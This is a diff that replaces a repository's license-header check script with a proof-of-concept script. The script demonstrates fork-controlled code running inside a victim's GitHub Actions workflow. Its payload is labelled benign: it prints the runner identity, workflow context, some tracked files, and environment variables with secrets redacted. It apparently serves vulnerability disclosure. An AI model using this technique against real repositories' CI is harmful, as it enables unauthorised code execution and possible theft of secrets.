@@ -1,35 +1,41 @@
 #!/bin/bash
-LICENSE_HEADER="\
-// Copyright (C) 2025 Example Org
-//
-// This program is free software: you can redistribute it and/or modify
-// it under the terms of the GNU General Public License as published by
-// the Free Software Foundation, either version 3 of the License, or
-// (at your option) any later version.
-//
-// This program is distributed in the hope that it will be useful,
-// but WITHOUT ANY WARRANTY; without even the implied warranty of
-// MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-// GNU General Public License for more details.
-//
-// You should have received a copy of the GNU General Public License
-// along with this program.  If not, see <http://www.gnu.org/licenses/>."
+# PoC: fork-controlled .github/workflows/license.sh executed in victim's Actions
+# context by the License workflow (see .github/workflows/license.yml).
+# This script is benign: it prints a runtime snapshot and exits 0.
 
-# Check for two newlines after the license header
-LICENSE_HEADER_LEN=$(("${#LICENSE_HEADER}" + 2))
+set -u
 
-exit_code=0
-
-for file in $(git ls-files -- '*.rs' '*.h' '*.hpp' '*.c' '*.cpp'); do
-    contents=$(head -c $LICENSE_HEADER_LEN "$file")
-
-    if [ "$contents" == "$LICENSE_HEADER" ]; then
-        continue
-    fi
-
-    exit_code=$((exit_code + 1))
-
-    echo "$file" >&2
-done
-
-exit $exit_code
+echo "============================================================"
+echo "PoC: attacker-controlled license.sh executed"
+echo "============================================================"
+echo
+echo "[identity]"
+echo "  whoami: $(whoami)"
+echo "  id:     $(id)"
+echo "  host:   $(hostname)"
+echo "  pwd:    $(pwd)"
+echo
+echo "[actions context]"
+echo "  repo:              ${GITHUB_REPOSITORY:-unset}"
+echo "  event:             ${GITHUB_EVENT_NAME:-unset}"
+echo "  ref:               ${GITHUB_REF:-unset}"
+echo "  head_ref:          ${GITHUB_HEAD_REF:-unset}"
+echo "  base_ref:          ${GITHUB_BASE_REF:-unset}"
+echo "  actor:             ${GITHUB_ACTOR:-unset}"
+echo "  triggering_actor:  ${GITHUB_TRIGGERING_ACTOR:-unset}"
+echo "  run_id:            ${GITHUB_RUN_ID:-unset}"
+echo "  runner_name:       ${RUNNER_NAME:-unset}"
+echo "  runner_os:         ${RUNNER_OS:-unset}"
+echo "  runner_arch:       ${RUNNER_ARCH:-unset}"
+echo "  workspace:         ${GITHUB_WORKSPACE:-unset}"
+echo
+echo "[checked-out tree (first 20 files)]"
+git ls-files 2>/dev/null | head -20
+echo
+echo "[env snapshot, secrets redacted]"
+env | grep -E '^(GITHUB_|RUNNER_|CI|HOME|USER|SHELL)' | grep -viE '(TOKEN|KEY|SECRET|AUTH|PASSWORD)' | sort
+echo
+echo "============================================================"
+echo "END OF PoC"
+echo "============================================================"
+exit 0
